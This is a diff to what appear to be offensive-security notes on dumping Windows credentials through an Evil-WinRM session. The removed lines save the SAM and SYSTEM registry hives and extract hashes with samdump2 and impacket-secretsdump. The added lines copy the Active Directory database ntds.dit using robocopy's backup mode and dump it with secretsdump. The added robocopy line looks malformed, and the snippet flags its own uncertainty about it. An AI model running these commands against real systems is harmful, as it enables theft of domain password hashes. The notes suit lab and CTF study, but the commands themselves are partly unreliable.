@@ -96,12 +96,14 @@ upload script.cmd
 diskshadow /s script.cmd
 ```
 
-# Within Evil-WinRM
-reg save hklm\system .\system
-reg save hklm\sam.\sam
-download sam
-download system
+Copy NTDS
+```
+# /b option must be used to leverage backup API. It won't copy anything otherwise.
+robocopy /b E:\Windows\ntds.dit ntds.dit # May not be accurate, check robocopy doc
+ntds.dit
+```
 
-# Outside Evil-WinRM, use one of the commands below
-samdump2 system sam
-impacket-secretsdump -sam sam -system system LOCAL
+Quit evil-winrm
+```
+impacket-secretsdump -system system -ntds ntds.dit LOCAL
+```
